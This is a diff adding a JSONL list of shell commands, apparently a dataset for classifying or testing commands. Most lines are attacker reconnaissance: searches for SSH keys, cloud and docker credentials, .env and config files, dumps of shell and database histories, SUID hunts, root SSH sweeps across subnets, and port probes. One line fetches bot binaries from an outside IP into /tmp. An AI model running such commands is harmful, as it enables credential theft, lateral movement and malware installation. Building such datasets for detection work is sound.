@@ -1,0 +1,50 @@
+{"id": "cmd-5acc62e236", "command": "file /sbin/*"}
+{"id": "cmd-83e52271a7", "command": "file /sbin/init"}
+{"id": "cmd-3bb7b5fa51", "command": "file /tmp/*"}
+{"id": "cmd-03063ea74e", "command": "file /usr/bin/*"}
+{"id": "cmd-126f7b0880", "command": "file /usr/sbin/*"}
+{"id": "cmd-e8b9167c06", "command": "find / -group root -perm -g=s 2>/dev/null"}
+{"id": "cmd-6c86ab8b42", "command": "find / -name"}
+{"id": "cmd-847cf98df1", "command": "find / -name \"*.pem\" 2>/dev/null"}
+{"id": "cmd-2db484d563", "command": "find / -name '*.env' 2>/dev/null"}
+{"id": "cmd-f80f0966bb", "command": "find / -name '*.pem' 2>/dev/null"}
+{"id": "cmd-515c67a006", "command": "find / -name '*.ppk' 2>/dev/null"}
+{"id": "cmd-5b640ef3b9", "command": "find / -name '*.tfvars' 2>/dev/null"}
+{"id": "cmd-fbcbff1981", "command": "find / -name 'authorized_keys' 2>/dev/null"}
+{"id": "cmd-5a8166b13c", "command": "find / -name 'config.php' 2>/dev/null"}
+{"id": "cmd-c11e52ed40", "command": "find / -name 'id_rsa' -o -name 'id_ed25519' 2>/dev/null"}
+{"id": "cmd-c8d215b984", "command": "find / -name 'id_rsa' 2>/dev/null"}
+{"id": "cmd-c325664d1d", "command": "find / -name 'kubeconfig' 2>/dev/null"}
+{"id": "cmd-349fda5aa2", "command": "find / -name 'terraform.tfstate' 2>/dev/null"}
+{"id": "cmd-7399ee6233", "command": "find / -name 'wp-config.php' 2>/dev/null"}
+{"id": "cmd-1a6801fbb9", "command": "find / -name id_rsa 2>/dev/null"}
+{"id": "cmd-287dbdadd1", "command": "find / -perm -4000 -type f 2>/dev/null"}
+{"id": "cmd-12c41d5d3d", "command": "find / -name '*.key' 2>/dev/null | head -10"}
+{"id": "cmd-ffd6b95dbb", "command": "find / -name 'config' -path '*/.aws/*' 2>/dev/null"}
+{"id": "cmd-8a1244d700", "command": "find / -name 'credentials' -path '*/.aws/*' 2>/dev/null"}
+{"id": "cmd-fbaa6c5587", "command": "find / -name 'config.json' -path '*/.docker/*' 2>/dev/null"}
+{"id": "cmd-3ced86c2dc", "command": "find / -name 'id_rsa' -not -path '*/proc/*' 2>/dev/null"}
+{"id": "cmd-675601325e", "command": "find / -name '*.pem' -not -path '*/proc/*' 2>/dev/null | head -10"}
+{"id": "cmd-424f0c84a9", "command": "find / -name '.aws' -type d 2>/dev/null"}
+{"id": "cmd-02171e9261", "command": "find / -name '.bash_history' 2>/dev/null"}
+{"id": "cmd-8621f06edb", "command": "find /home -name '.bash_history' 2>/dev/null -exec cat {} \\;"}
+{"id": "cmd-c2a4fb73c8", "command": "find /root -name '.bash_history' 2>/dev/null -exec cat {} \\;"}
+{"id": "cmd-db11a60de0", "command": "find / -name '.docker' -type d 2>/dev/null"}
+{"id": "cmd-f4cbe661d2", "command": "find / -name '.env' 2>/dev/null"}
+{"id": "cmd-e6db17cb8e", "command": "find / -name '.git-credentials' 2>/dev/null"}
+{"id": "cmd-5618043965", "command": "find / -name '.gitconfig' 2>/dev/null"}
+{"id": "cmd-7321375100", "command": "find / -name '.kube' -type d 2>/dev/null"}
+{"id": "cmd-2b973f7c18", "command": "find /home -name '.mysql_history' 2>/dev/null -exec cat {} \\;"}
+{"id": "cmd-edb97535e1", "command": "find / -name '.npmrc' 2>/dev/null"}
+{"id": "cmd-f212098abc", "command": "find /home -name '.psql_history' 2>/dev/null -exec cat {} \\;"}
+{"id": "cmd-23f0351a9d", "command": "find / -name '.pypirc' 2>/dev/null"}
+{"id": "cmd-accfd3a377", "command": "find /tmp -perm -4000 2>/dev/null"}
+{"id": "cmd-bcd91aec3b", "command": "findmnt"}
+{"id": "cmd-d6a221f3eb", "command": "firewall-cmd --list-all 2>/dev/null"}
+{"id": "cmd-b7c516040f", "command": "for a in x86 arm arm7 mips; do wget -q http://198.51.100.23/bot.$a -O /tmp/bot.$a; done"}
+{"id": "cmd-440ac4ada9", "command": "for h in $(cat hosts.txt); do ssh -o StrictHostKeyChecking=no root@$h id; done"}
+{"id": "cmd-db01decba5", "command": "for h in 10.0.0.{1..20}; do ssh -o ConnectTimeout=1 -o StrictHostKeyChecking=no root@$h id 2>/dev/null && echo $h; done"}
+{"id": "cmd-040f57e0ed", "command": "for i in $(seq 1 254); do ssh -o StrictHostKeyChecking=no -o ConnectTimeout=1 root@192.168.1.$i 'id' 2>/dev/null && echo 192.168.1.$i; done"}
+{"id": "cmd-dc61eeeef8", "command": "for i in 1 2 3 4 5; do ping -c 1 -W 1 172.31.37.$i > /dev/null && echo 172.31.37.$i up; done"}
+{"id": "cmd-b9bb34d661", "command": "for i in {1..254}; do ping -c 1 -W 1 192.168.1.$i > /dev/null && echo 192.168.1.$i; done"}
+{"id": "cmd-6f75c8c4f0", "command": "for p in 22 80 443 3306 6379 27017; do nc -z -w1 192.168.1.1 $p 2>/dev/null && echo \"Port $p open\"; done"}
